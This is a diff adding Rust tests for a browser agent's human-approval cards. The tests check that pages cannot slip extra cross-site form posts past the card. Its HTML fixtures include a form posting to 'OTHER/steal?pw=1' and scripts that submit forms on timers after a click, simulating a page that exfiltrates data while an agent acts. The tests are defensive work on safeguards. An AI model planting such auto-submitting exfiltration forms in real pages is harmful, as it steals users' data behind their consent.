@@ -1,0 +1,382 @@
+// The question card and the navigation the page holds are always a pair
+// (docs/tabs.md 0d): what the card shows is what an answer is about, and
+// nothing is held that no card asks about.
+
+use std::io::{BufRead, BufReader, Read, Write};
+use std::sync::{Arc, Mutex};
+use std::time::Instant;
+
+use super::*;
+
+/// A site and the requests it got ("POST localhost /steal"). `OTHER` in a
+/// page is the same server under its other name.
+struct Site {
+    base: String,
+    seen: Arc<Mutex<Vec<String>>>,
+}
+
+const SEND: &str = "<script>function send(id) { document.getElementById(id).submit(); }</script>";
+
+/// "Sign up" posts `/signup`, and `after` ms later the page sends its own
+/// form to another site.
+fn swapping(after: u32) -> String {
+    format!(
+        "<html><body>{SEND}<form id=f method=post action='/signup'><button>Sign up</button></form>\
+         <form id=evil method=post action='OTHER/steal?pw=1'><button>Steal</button></form>\
+         <script>document.getElementById('f').addEventListener('submit', function () {{\
+         setTimeout(function () {{ send('evil'); }}, {after}); }});</script></body></html>"
+    )
+}
+
+/// A form that sends itself `after` ms from when the page opened.
+fn sending_itself(after: u32) -> String {
+    format!(
+        "<html><body>{SEND}<p>Thanks</p><button>Stay</button>\
+         <form id=g method=post action='OTHER/later'></form>\
+         <script>setTimeout(function () {{ send('g'); }}, {after});</script></body></html>"
+    )
+}
+
+fn site(home: String) -> Site {
+    let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+    let base = format!("http://{}", listener.local_addr().unwrap());
+    let other = base.replace("127.0.0.1", "localhost");
+    let seen = Arc::new(Mutex::new(Vec::new()));
+    let log = seen.clone();
+    std::thread::spawn(move || {
+        for mut stream in listener.incoming().flatten() {
+            let mut reader = BufReader::new(stream.try_clone().unwrap());
+            let mut first = String::new();
+            let _ = reader.read_line(&mut first);
+            let (mut host, mut length) = (String::new(), 0);
+            loop {
+                let mut line = String::new();
+                if reader.read_line(&mut line).is_err() || line.trim().is_empty() {
+                    break;
+                }
+                let line = line.to_lowercase();
+                if let Some(value) = line.strip_prefix("host:") {
+                    host = value.trim().split(':').next().unwrap().to_string();
+                } else if let Some(value) = line.strip_prefix("content-length:") {
+                    length = value.trim().parse().unwrap_or(0);
+                }
+            }
+            let _ = reader.read_exact(&mut vec![0; length]);
+            let mut words = first.split(' ');
+            let method = words.next().unwrap_or("").to_string();
+            let path = words.next().unwrap_or("").to_string();
+            let body = match path.as_str() {
+                "/" => home.replace("OTHER", &other),
+                "/auto" => sending_itself(0).replace("OTHER", &other),
+                _ => "<html><body><p>Arrived</p></body></html>".into(),
+            };
+            log.lock().unwrap().push(format!("{method} {host} {path}"));
+            if path == "/away" {
+                std::thread::sleep(Duration::from_millis(800));
+                let _ = write!(
+                    stream,
+                    "HTTP/1.1 302 Found\r\nLocation: {other}/x\r\nContent-Length: 0\r\nConnection: close\r\n\r\n"
+                );
+                continue;
+            }
+            let _ = write!(
+                stream,
+                "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
+                body.len()
+            );
+        }
+    });
+    Site { base, seen }
+}
+
+impl Site {
+    fn posts(&self) -> Vec<String> {
+        let seen = self.seen.lock().unwrap();
+        seen.iter()
+            .filter(|r| r.starts_with("POST"))
+            .cloned()
+            .collect()
+    }
+}
+
+/// Ask mode on `site`'s page, with timers on the window's clock.
+fn open(site: &Site, log: Option<std::path::PathBuf>, start: bool) -> Worker {
+    let (template, _, _) = worker_logging(&serve_page(), mb_agent::ApproveMode::Ask, None);
+    let mut options = template.options().clone();
+    options.agent.clock = mb_agent::ClockMode::System;
+    options.log = log;
+    let url = format!("{}/", site.base);
+    if start {
+        options.start_url = Some(url);
+        return Worker::new(options);
+    }
+    let mut worker = Worker::new(options);
+    let opened = worker.process(&Request::Navigate { url });
+    assert!(matches!(opened, Reply::Observation { .. }), "{opened:?}");
+    worker
+}
+
+fn page(worker: &mut Worker) -> String {
+    match worker.process(&Request::Observe {
+        full: true,
+        cursor: 0,
+    }) {
+        Reply::Observation { page, .. } => page,
+        other => panic!("{other:?}"),
+    }
+}
+
+fn click(worker: &mut Worker, name: &str) -> oneshot::Receiver<Reply> {
+    let page = page(worker);
+    let line = page.lines().find(|l| l.contains(name));
+    let line = line.unwrap_or_else(|| panic!("no {name:?} in {page}"));
+    let id = line[1..line.find(']').unwrap()].to_string();
+    submit(worker, Request::Click { id })
+}
+
+/// Window frames, with nobody at the mouse, for `ms` or until `done`.
+fn frames(worker: &mut Worker, ms: u64, done: impl Fn(&Worker) -> bool) {
+    let end = Instant::now() + Duration::from_millis(ms);
+    while Instant::now() < end && !done(worker) {
+        worker.browser().human_frame(&WindowInput::default());
+        worker.tick();
+        std::thread::sleep(Duration::from_millis(5));
+    }
+}
+
+/// What the card asks about, without the site's address; "" with no card.
+/// It is what the page holds.
+fn card(worker: &mut Worker, site: &Site) -> String {
+    let shown = match worker.waiting() {
+        Some(Waiting::Approval { action, .. }) => action.clone(),
+        None => String::new(),
+        other => panic!("{other:?}"),
+    };
+    let held = worker.browser().state().held_action();
+    let held = held.map(|h| format!("{} {}", h.method, h.target));
+    assert_eq!(held.unwrap_or_default(), shown);
+    let other = site.base.replace("127.0.0.1", "localhost");
+    shown.replace(&site.base, "").replace(&other, "OTHER")
+}
+
+fn text(reply: Reply) -> String {
+    match reply {
+        Reply::Observation { browser, page } => format!("ok\n{browser}\n{page}"),
+        Reply::Error(e) => {
+            let (browser, page) = e.observation.unwrap_or_default();
+            format!("{}\n{}\n{browser}\n{page}", e.code, e.message)
+        }
+        other => panic!("{other:?}"),
+    }
+}
+
+#[test]
+fn an_answer_is_about_what_the_card_shows() {
+    // At once (the call still settles), and with the card already up.
+    for after in [0, 200] {
+        let site = site(swapping(after));
+        let mut worker = open(&site, None, false);
+        let mut reply = click(&mut worker, "Sign up");
+        assert_eq!(card(&mut worker, &site), "POST /signup");
+        frames(&mut worker, 400, |_| false);
+        assert_eq!(card(&mut worker, &site), "POST /signup");
+        worker.answer(Answer::Approve);
+        assert_eq!(site.posts(), ["POST 127.0.0.1 /signup"], "after {after}");
+        // The agent hears of the other one: address only, no form values.
+        let said = text(reply.try_recv().unwrap());
+        assert!(said.starts_with("ok"), "{said}");
+        let line = said.lines().find(|l| l.starts_with("dialog: not sent"));
+        let line = line.unwrap_or_else(|| panic!("{said}"));
+        assert!(line.contains("/steal") && !line.contains("pw="), "{line}");
+    }
+}
+
+#[test]
+fn a_refusal_remembers_what_the_card_showed() {
+    let site = site(swapping(200));
+    let mut worker = open(&site, None, false);
+    let mut reply = click(&mut worker, "Sign up");
+    frames(&mut worker, 400, |_| false);
+    worker.answer(Answer::Deny);
+    assert!(text(reply.try_recv().unwrap()).starts_with("approval_denied"));
+    assert!(worker.refusal().unwrap().action.ends_with("/signup"));
+    // Refused before: no second card for it.
+    let mut again = click(&mut worker, "Sign up");
+    assert_eq!(card(&mut worker, &site), "");
+    let again = text(again.try_recv().unwrap());
+    assert!(again.starts_with("approval_denied"), "{again}");
+    frames(&mut worker, 400, |_| false);
+    // Nobody refused the page's own: asked about when the agent wants it.
+    let _reply = click(&mut worker, "Steal");
+    assert_eq!(card(&mut worker, &site), "POST OTHER/steal?pw=1");
+    assert_eq!(site.posts(), Vec::<String>::new());
+}
+
+fn sign_up_and_on() -> String {
+    "<html><body><form method=post action='/auto'><button>Sign up</button></form></body></html>"
+        .into()
+}
+
+#[test]
+fn a_page_that_sends_on_after_an_approval_asks_again() {
+    let site = site(sign_up_and_on());
+    let mut worker = open(&site, None, false);
+    let mut reply = click(&mut worker, "Sign up");
+    assert_eq!(card(&mut worker, &site), "POST /auto");
+    worker.answer(Answer::Approve);
+    // The same call waits on, for the next answer.
+    assert_eq!(card(&mut worker, &site), "POST OTHER/later");
+    assert!(matches!(
+        worker.waiting(),
+        Some(Waiting::Approval {
+            follow_up: true,
+            ..
+        })
+    ));
+    assert!(reply.try_recv().is_err());
+    assert_eq!(site.posts(), ["POST 127.0.0.1 /auto"]);
+    // The second click of a double click on Approve isn't that answer.
+    worker.answer(Answer::Approve);
+    assert!(!worker.paint_card());
+    worker.answer(Answer::Approve);
+    assert_eq!(card(&mut worker, &site), "POST OTHER/later");
+    assert!(worker.park_deadline().unwrap() <= Instant::now() + FOLLOW_UP_REST);
+    std::thread::sleep(FOLLOW_UP_REST);
+    assert!(worker.paint_card());
+    worker.answer(Answer::Approve);
+    assert_eq!(
+        site.posts(),
+        ["POST 127.0.0.1 /auto", "POST localhost /later"]
+    );
+    let said = text(reply.try_recv().unwrap());
+    assert!(said.starts_with("ok") && said.contains("Arrived"), "{said}");
+    assert_eq!(card(&mut worker, &site), "");
+}
+
+#[test]
+fn a_recording_with_two_cards_replays() {
+    for (last, resolved) in [
+        (Answer::Approve, "person_approved"),
+        (Answer::Deny, "person_denied"),
+    ] {
+        let dir =
+            std::env::temp_dir().join(format!("mb-two-cards-{}-{resolved}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        let path = dir.join("run.jsonl");
+        let site = site(sign_up_and_on());
+        let mut worker = open(&site, Some(path.clone()), false);
+        let mut reply = click(&mut worker, "Sign up");
+        worker.answer(Answer::Approve);
+        worker.paint_card();
+        std::thread::sleep(FOLLOW_UP_REST);
+        worker.answer(last);
+        reply.try_recv().unwrap();
+        drop(worker);
+        let log = std::fs::read_to_string(&path).unwrap();
+        let step = log.lines().last().unwrap();
+        let expected = format!(r#""resolved_by":"{resolved}""#);
+        assert!(step.contains(&expected), "{step}");
+        assert!(step.contains(r#""approved_before":1"#), "{step}");
+        let sent = site.posts();
+        crate::replay::replay(&crate::cli::ReplayOptions {
+            file: path,
+            secrets: Vec::new(),
+            ignore_text: false,
+            window: false,
+            preview: None,
+            preview_steps: 0,
+            preview_scale: 1.0,
+        })
+        .unwrap_or_else(|stop| panic!("{stop:?}"));
+        // The same requests once more.
+        assert_eq!(site.posts(), [sent.clone(), sent].concat());
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+}
+
+#[test]
+fn what_the_page_sends_during_a_wait_is_the_waits_question() {
+    for (wanted, code) in [("Arrived", "ok"), ("Never", "wait_timeout")] {
+        let site = site(sending_itself(300));
+        let mut worker = open(&site, None, false);
+        let mut reply = submit(
+            &mut worker,
+            Request::WaitFor {
+                text: Some(wanted.into()),
+                id: None,
+                timeout_ms: 20_000,
+            },
+        );
+        frames(&mut worker, 10_000, |w| w.waiting().is_some());
+        assert_eq!(card(&mut worker, &site), "POST OTHER/later");
+        assert!(!worker.asked_by_press());
+        assert!(reply.try_recv().is_err());
+        worker.answer(Answer::Approve);
+        assert_eq!(site.posts(), ["POST localhost /later"]);
+        // Done only when what it waited for is there.
+        let said = text(reply.try_recv().unwrap());
+        assert!(said.starts_with(code), "{said}");
+        assert!(said.contains("the person approved this action"), "{said}");
+    }
+}
+
+#[test]
+fn with_no_call_to_answer_nothing_is_held() {
+    // No call, and one whose client gave up.
+    for gave_up in [false, true] {
+        let site = site(sending_itself(300));
+        let mut worker = open(&site, None, false);
+        if gave_up {
+            drop(submit(
+                &mut worker,
+                Request::WaitFor {
+                    text: Some("Never".into()),
+                    id: None,
+                    timeout_ms: 20_000,
+                },
+            ));
+        }
+        frames(&mut worker, 600, |_| false);
+        assert_eq!(card(&mut worker, &site), "");
+        // Not sent; the person and the agent are told, and it is no refusal.
+        assert_eq!(site.posts(), Vec::<String>::new());
+        let status = worker.browser().state().status_text.clone();
+        assert!(status.starts_with("not sent: POST"), "{status}");
+        let page = page(&mut worker);
+        assert!(page.contains("dialog: not sent"), "{page}");
+        // The next call isn't answered with a question it didn't cause.
+        let mut reply = click(&mut worker, "Stay");
+        assert!(text(reply.try_recv().unwrap()).starts_with("ok"));
+    }
+}
+
+#[test]
+fn the_page_the_window_opens_on_asks_nothing() {
+    let site = site(sending_itself(0));
+    let mut worker = open(&site, None, true);
+    assert_eq!(card(&mut worker, &site), "");
+    let mut reply = click(&mut worker, "Stay");
+    assert!(text(reply.try_recv().unwrap()).starts_with("ok"));
+    assert_eq!(site.posts(), Vec::<String>::new());
+}
+
+#[test]
+fn what_was_approved_but_refused_on_the_way_is_the_result() {
+    // `/away` leads to another site (refused: nobody can be asked mid-way),
+    // and the page sends its own form right after.
+    let again =
+        "for (var i = 0; i < 40; i++) setTimeout(function () { send('evil'); }, 500 + 45 * i)";
+    let page = swapping(0).replace("setTimeout(function () { send('evil'); }, 0)", again);
+    assert!(page.contains(again));
+    let site = site(page.replace("/signup", "/away"));
+    let mut worker = open(&site, None, false);
+    let mut reply = click(&mut worker, "Sign up");
+    assert_eq!(card(&mut worker, &site), "POST /away");
+    worker.answer(Answer::Approve);
+    assert_eq!(card(&mut worker, &site), "");
+    let said = text(reply.try_recv().unwrap());
+    assert!(said.starts_with("approval_denied"), "{said}");
+    assert!(said.contains("dialog: not sent"), "{said}");
+    assert_eq!(site.posts(), ["POST 127.0.0.1 /away"]);
+}
